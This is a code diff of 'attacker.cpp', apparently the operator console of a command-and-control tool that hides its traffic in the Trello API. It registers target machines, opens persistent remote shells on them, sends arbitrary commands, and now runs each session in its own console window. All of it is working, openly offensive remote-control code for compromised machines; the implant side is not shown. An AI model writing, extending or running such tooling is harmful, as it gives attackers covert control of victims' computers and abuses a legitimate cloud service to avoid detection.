@@ -1,7 +1,9 @@
 // attacker.cpp (interactive version)
 // Compile: cl /EHsc attacker.cpp /link winhttp.lib
 
+#define NOMINMAX
 #include "http_utils.h"
+#include <windows.h>
 #include <string> 
 #include <iostream>
 #include <thread>
@@ -382,36 +384,121 @@ std::string WaitForResult(const std::string& resListId, int timeoutSecs = 30) {
     }
 }
 
-int main() {
-    // std::cout << "Trello C2 Attacker Console - Multi-Target\n";
-    // std::cout << "Discovering existing targets...\n";
-    // NewMachineRegistrations();
-    // DiscoverExistingTargets();
+void RunInteractiveSession(const std::string& targetKey,
+    const std::string& cmdListId,
+    const std::string& resListId,
+    int pollIntervalSecs) 
+{
+    // Ensure a persistent shell is running
+    PostCommandToTarget(cmdListId, "!session_start");
+    std::string sessionResp = WaitForResult(resListId, pollIntervalSecs * 2 + 10);
+    if (sessionResp.empty() || 
+    (sessionResp.find("Session started") == std::string::npos &&
+    sessionResp.find("already active") == std::string::npos)) 
+    {
+        std::cout << "[-] Failed to start session. Response: " << sessionResp << std::endl;
+        return;
+    } else if (sessionResp.find("already active") != std::string::npos) {
+        std::cout << "[+] Session was already active.\n";
+    } else {
+        std::cout << "[+] " << sessionResp << std::endl;
+    }
 
-    // if (targets.empty()) {
-    //     std::cout << "[!] No active targets found. Exiting.\n";
-    //     return 0;
-    // }
+    // Clear stale results
+    FetchAllResultsForTarget(resListId);
 
-    // Main menu: select a target
+    // Interactive loop
+    std::cout << "Type commands below. Use 'exit' to quit.\n";
+    while (true) {
+        std::cout << targetKey << " > ";
+        std::string cmd;
+        std::getline(std::cin, cmd);
+
+        if (cmd.empty()) continue;
+
+        // Update local poll interval if command sets it
+        if (cmd.rfind("!set_poll ", 0) == 0) {
+            try {
+                int secs = std::stoi(cmd.substr(10));
+                if (secs >= 1) {
+                    pollIntervalSecs = secs;
+                    PostCommandToTarget(cmdListId, "!set_poll " + std::to_string(secs));
+                }
+            } catch (...) {}
+        }
+
+        if (cmd == "exit" || cmd == "quit") {
+            PostCommandToTarget(cmdListId, "!session_stop");
+            std::this_thread::sleep_for(std::chrono::seconds(3));
+            FetchAllResultsForTarget(resListId);
+            break;
+        }
+
+        // Send command
+        PostCommandToTarget(cmdListId, cmd);
+
+        // Wait for output using dynamic poll interval
+        const int maxTries = 5;
+        bool gotOutput = false;
+        for (int i = 0; i < maxTries; ++i) {
+            std::this_thread::sleep_for(std::chrono::seconds(pollIntervalSecs));
+            std::string listPath = "/1/lists/" + resListId + "/cards?filter=open";
+            std::wstring wListPath = BuildPath(listPath);
+            std::string cardsJson = HttpGet(L"api.trello.com", wListPath.c_str());
+            if (!cardsJson.empty()) {
+                auto cardIds = JsonExtractArrayStrings(cardsJson, "id");
+                if (!cardIds.empty()) {
+                    if (FetchAllResultsForTarget(resListId)) {
+                        gotOutput = true;
+                        break;
+                    }
+                }
+            }
+        }
+
+        if (!gotOutput) {
+            std::cout << "[!] No response after " << maxTries * pollIntervalSecs << " seconds." << std::endl;
+        }
+    }
+}
+
+int main(int argc, char* argv[]) {
+    // ------------------------------------------------------------
+    // If launched with "--interactive", run a single target session
+    // ------------------------------------------------------------
+    if (argc >= 5 && std::string(argv[1]) == "--interactive") {
+        std::string targetKey     = argv[2];
+        std::string cmdListId     = argv[3];
+        std::string resListId     = argv[4];
+        int pollIntervalSecs      = (argc >= 6) ? std::stoi(argv[5]) : 5;
+        RunInteractiveSession(targetKey, cmdListId, resListId, pollIntervalSecs);
+        return 0;
+    }
+
+    // ------------------------------------------------------------
+    // Otherwise, run the multi‑target management console
+    // ------------------------------------------------------------
     while (true) {
         std::cout << "\n--- Available Targets ---\n";
+
+        // 1. Process new registrations
         NewMachineRegistrations();
 
-        // // Give new targets time to receive list IDs and post their status/heartbeat
-        std::cout << "Waiting for 15 seconds...\n";
+        // 2. Short wait to let newly provisioned targets post status/heartbeat
+        std::cout << "Refreshing targets...\n";
         std::this_thread::sleep_for(std::chrono::seconds(15));
 
-        std::cout << "Discovering existing targets...\n";
+        // 3. Discover all targets (online and offline)
         DiscoverExistingTargets();
 
         if (targets.empty()) {
-            std::cout << "[!] No active targets found. Exiting.\n";
-            return 0;
+            std::cout << "[!] No targets found. Exiting...\n";
+            exit(1);
         }
 
+        // 4. Display the menu
         int idx = 1;
-        std::vector<std::string> keys;   // to map user input to map key
+        std::vector<std::string> keys;
         for (const auto& pair : targets) {
             const Target& t = pair.second;
             std::cout << "  " << idx << ". " << pair.first
@@ -419,13 +506,32 @@ int main() {
             keys.push_back(pair.first);
             ++idx;
         }
+        std::cout << "  R. Refresh targets\n";
         std::cout << "  0. Quit\n";
-        std::cout << "Select target (1-" << keys.size() << "): ";
+        std::cout << "Select target (1-" << keys.size() << "), R to refresh, 0 to quit: ";
+
+        std::string choiceStr;
+        std::cin >> choiceStr;
+
+        // Handle refresh request
+        if (choiceStr == "R" || choiceStr == "r") {
+            continue;   // loop again -> refresh
+        }
+
+        // Convert to integer
         int choice;
-        std::cin >> choice;
+        try {
+            choice = std::stoi(choiceStr);
+        } 
+        catch (...) {
+            std::cout << "[!] Invalid choice.\n";
+            std::cin.clear();
+            std::cin.ignore(std::numeric_limits<std::streamsize>::max(), '\n');
+            continue;
+        }
 
         if (choice == 0) {
-            break;   // exit console
+            break;   // exit management console
         }
         if (choice < 1 || choice > (int)keys.size()) {
             std::cout << "[!] Invalid choice.\n";
@@ -434,90 +540,36 @@ int main() {
             continue;
         }
 
+        // 5. Selected target – launch interactive session in a new console window
         std::string selectedKey = keys[choice - 1];
         Target& tgt = targets[selectedKey];
-        std::cout << "[*] Connecting to " << selectedKey << " ...\n";
 
-        // --- Step 1: Ensure a persistent shell is running on the target ---
-        std::cout << "[*] Starting interactive session (sending !session_start)...\n";
-        PostCommandToTarget(tgt.cmdListId, "!session_start");
+        // Build command line for the child process
+        std::string cmdLine = "attacker.exe --interactive \"" + selectedKey + "\" \"" +
+                              tgt.cmdListId + "\" \"" + tgt.resListId + "\" " +
+                              std::to_string(tgt.pollIntervalSecs);
 
-        std::string sessionResp = WaitForResult(tgt.resListId, 30);
-        if (sessionResp.empty() || sessionResp.find("Session started") == std::string::npos) {
-            if (sessionResp.find("already active") != std::string::npos) {
-                std::cout << "[+] Session was already active.\n";
-            } else {
-                std::cout << "[-] Failed to start session. Response: " << sessionResp << std::endl;
-                continue;  // back to target selection
-            }
+        // Prepare mutable buffer for CreateProcess
+        std::vector<char> cmdBuffer(cmdLine.begin(), cmdLine.end());
+        cmdBuffer.push_back('\0');
+
+        STARTUPINFO si = { sizeof(si) };
+        PROCESS_INFORMATION pi;
+        if (CreateProcess(NULL, cmdBuffer.data(), NULL, NULL, FALSE,
+                          CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi)) {
+            CloseHandle(pi.hProcess);
+            CloseHandle(pi.hThread);
+            std::cout << "[*] Interactive session started in a new window for "
+                      << selectedKey << "\n";
         } else {
-            std::cout << "[+] " << sessionResp << std::endl;
+            std::cout << "[-] Failed to launch interactive session. Error: "
+                      << GetLastError() << "\n";
         }
 
-        // --- Step 2: Interactive command loop ---
-        // Clear any stale results before we start sending commands.
-        FetchAllResultsForTarget(tgt.resListId);   // discard old output
-
-        std::cin.ignore(std::numeric_limits<std::streamsize>::max(), '\n'); // flush input buffer
-
-        std::cout << "Type commands below. Use 'exit' to quit interactive mode.\n";
-        while (true) {
-            std::cout << selectedKey << " > ";
-            std::string cmd;
-            std::getline(std::cin, cmd);
-
-            if (cmd.empty())
-                continue;
-
-            // if (cmd.rfind("!set_poll ", 0) == 0) {
-            //     try {
-            //         int secs = std::stoi(cmd.substr(10));
-            //         if (secs < 1) secs = 1;
-            //         tgt.pollIntervalSecs = secs;
-            //         PostCommandToTarget(tgt.cmdListId, "!set_poll " + std::to_string(secs));
-            //         break;
-            //     } catch (...) {
-            //         std::cout << "[!] Invalid interval. Use: !set_poll <seconds>\n";
-            //     }
-            // }
-
-            else if (cmd == "exit" || cmd == "quit") {
-                // Gracefully stop the session
-                PostCommandToTarget(tgt.cmdListId, "!session_stop");
-                // Optionally read the stop confirmation (or ignore)
-                std::this_thread::sleep_for(std::chrono::seconds(3));
-                FetchAllResultsForTarget(tgt.resListId); // clean up
-                break;
-            }
-
-            // Send the command
-            PostCommandToTarget(tgt.cmdListId, cmd);
-
-            // Wait a moment, then fetch & print output
-            // (simple polling: try a few times)
-            const int maxTries = 5;
-            bool gotOutput = false;
-            for (int i = 0; i < maxTries; ++i) {
-                std::this_thread::sleep_for(std::chrono::seconds(tgt.pollIntervalSecs));
-                // FetchAllResultsForTarget prints all found output and deletes the cards
-                // If any output was printed, we consider the command done.
-                std::string listPath = "/1/lists/" + tgt.resListId + "/cards?filter=open";
-                std::wstring wListPath = BuildPath(listPath);
-                std::string cardsJson = HttpGet(L"api.trello.com", wListPath.c_str());
-                if (!cardsJson.empty()) {
-                    auto cardIds = JsonExtractArrayStrings(cardsJson, "id");
-                    if (!cardIds.empty()) {
-                        bool found = FetchAllResultsForTarget(tgt.resListId); // print & delete
-                        if (found) {
-                            gotOutput = true;
-                            break;
-                        }
-                    }
-                }
-            }
-        }
+        // Flush input buffer before next menu display
+        std::cin.ignore(std::numeric_limits<std::streamsize>::max(), '\n');
     }
-    std::cout << "[*] Left interactive mode for all targets."  << ".\n";
+
     std::cout << "Goodbye.\n";
     return 0;
 }
